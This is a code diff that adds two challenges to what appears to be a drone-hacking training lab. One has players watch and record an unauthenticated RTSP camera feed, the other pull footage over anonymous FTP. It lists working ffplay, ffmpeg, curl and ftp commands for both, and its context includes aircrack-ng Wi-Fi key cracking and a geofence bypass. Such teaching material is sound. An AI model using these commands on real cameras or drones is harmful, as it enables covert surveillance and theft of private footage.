@@ -96,6 +96,29 @@ SOLUTIONS = {
             "goto 38.0 -123.0 40             (a point that used to be outside the fence)",
         ],
     },
+    "camera_rtsp": {
+        "title": "Open Lens",
+        "idea": "The payload camera streams over RTSP with no authentication. Point "
+                "any player at the stream to watch the operator's live feed, then "
+                "record it to disk.",
+        "steps": [
+            "rtsp scan",
+            "rtsp open",
+            "rtsp record",
+        ],
+    },
+    "camera_ftp": {
+        "title": "Loose Footage",
+        "idea": "Onboard storage is shared over FTP with anonymous login enabled. "
+                "Log in with no password, list the files, and pull the recorded "
+                "footage down.",
+        "steps": [
+            "ftp scan",
+            "ftp login",
+            "ftp list",
+            "ftp get flight_2024-11-03.mp4",
+        ],
+    },
 }
 
 
@@ -128,6 +151,16 @@ REAL_TOOLS = {
         "curl -s http://HOST:5000/range/wordlist.txt -o words.txt",
         "aircrack-ng -w words.txt hs.cap      # -> KEY FOUND! [ flyhigh1 ]",
         "# then, on the big screen's drone:  wifi connect --ssid <scanned> --psk flyhigh1",
+    ],
+    "camera_rtsp": [
+        "ffplay rtsp://HOST:8554/drone                              # watch the live feed",
+        "ffmpeg -rtsp_transport tcp -i rtsp://HOST:8554/drone -t 10 -c copy loot.mp4   # record it",
+        "# (VLC also works: vlc rtsp://HOST:8554/drone)",
+    ],
+    "camera_ftp": [
+        "curl ftp://HOST:2121/flight_2024-11-03.mp4 -o loot.mp4     # anonymous download",
+        "# or an interactive client:",
+        "ftp HOST 2121        # user: anonymous  (no password)  ->  ls  ->  get flight_2024-11-03.mp4",
     ],
 }
 
